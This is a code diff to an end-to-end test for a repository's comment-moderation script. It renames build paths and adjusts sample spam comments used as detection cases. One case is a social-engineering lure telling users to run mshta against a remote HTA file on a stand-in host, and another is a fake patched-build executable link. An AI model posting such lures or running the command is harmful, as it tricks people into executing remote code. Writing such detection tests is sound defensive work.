@@ -8,7 +8,7 @@ import { fileURLToPath } from "node:url";
 const SELF = fileURLToPath(import.meta.url);
 const ROOT = join(dirname(SELF), "..");
 const SCRIPT = join(ROOT, "scripts", "comment-moderation.ts");
-const OUT = join(ROOT, ".openbot-build", "comment-moderation-e2e");
+const OUT = join(ROOT, ".brewbot-build", "comment-moderation-e2e");
 const REPOSITORY = "openbot-hub/openbot";
 const REPO_TOKEN = "repo-token";
 const BLOCK_TOKEN = "block-token";
@@ -297,7 +297,7 @@ async function main(): Promise<void> {
       status: result.status,
       stdout: result.stdout,
       stderr: result.stderr,
-      decision: readDecision(join(caseDir, ".openbot-build", "comment-moderation", "report.json")),
+      decision: readDecision(join(caseDir, ".brewbot-build", "comment-moderation", "report.json")),
       calls: readCalls(callsPath),
     };
   }
@@ -423,7 +423,7 @@ async function main(): Promise<void> {
       ["an mshta lure", "Press Win + R and type mshta https://x.example/a.hta", "system-binary"],
       [
         "an executable link",
-        "Patched build: https://www.mediafire.com/file/abc/OpenBot-fix.exe/file",
+        "Patched build: https://www.mediafire.com/file/abc/BrewBot-fix.exe/file",
         "executable-link",
       ],
       [
